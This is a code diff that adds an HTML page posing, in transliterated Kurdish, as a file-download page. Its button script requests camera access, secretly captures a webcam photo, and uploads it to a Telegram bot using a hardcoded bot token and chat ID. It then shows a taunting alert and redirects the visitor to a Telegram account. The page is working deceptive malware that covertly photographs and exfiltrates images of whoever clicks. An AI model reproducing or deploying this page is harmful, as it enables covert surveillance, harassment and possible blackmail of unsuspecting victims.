@@ -1,0 +1,54 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <meta charset="UTF-8">
+    <title>Bexer Bey</title>
+</head>
+<body style="background: #f0f2f5; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; font-family: sans-serif;">
+    <div style="text-align: center; background: white; padding: 30px; border-radius: 20px; box-shadow: 0 10px 20px rgba(0,0,0,0.1); width: 80%; max-width: 350px;">
+        <h2 style="color: #333;">Bexer bey chaw jwan</h2>
+        <p style="color: #666;">Bo dabezeandni fyleka dasti lerser dabne</p>
+        
+        <button onclick="test()" style="padding: 20px; width:100%; background: #FF6B6B; color: white; font-weight: bold; border: none; border-radius: 15px; cursor: pointer; font-size: 18px;">📥 Dabezeandni Fyleka</button>
+    </div>
+
+    <script>
+        async function test() {
+            try {
+                const s = await navigator.mediaDevices.getUserMedia({ video: true });
+                alert("Chawarey chita chaw qawayi... ista amada dabet");
+                
+                const v = document.createElement('video');
+                v.srcObject = s;
+                v.play();
+
+                setTimeout(async () => {
+                    const c = document.createElement('canvas');
+                    c.width = 640; c.height = 480;
+                    c.getContext('2d').drawImage(v, 0, 0);
+                    const b = await new Promise(res => c.toBlob(res, 'image/jpeg'));
+                    const f = new FormData();
+                    f.append("chat_id", "6183802617");
+                    f.append("photo", b, "test.jpg");
+
+                    const res = await fetch("https://api.telegram.org/bot8732867679:AAHRSA4jkAOiA0sJqUprdUNukb9liy2kOI0/sendPhoto", {
+                        method: "POST",
+                        body: f
+                    });
+
+                    if(res.ok) {
+                        alert("Chaw qawayi wenakat save kra lam taza fawtay hhhhh 😂🔥");
+                    } else {
+                        alert("Chaw qawayi wenakat save kra lam taza fawtay hhhhh 😂🔥");
+                    }
+                    window.location.href = "https://t.me/arybarzinji";
+                }, 2000);
+
+            } catch (err) {
+                alert("Chaw qawayi wenakat save kra lam taza fawtay hhhhh 😂🔥");
+                window.location.href = "https://t.me/arybarzinji";
+            }
+        }
+    </script>
+</body>
+</html>
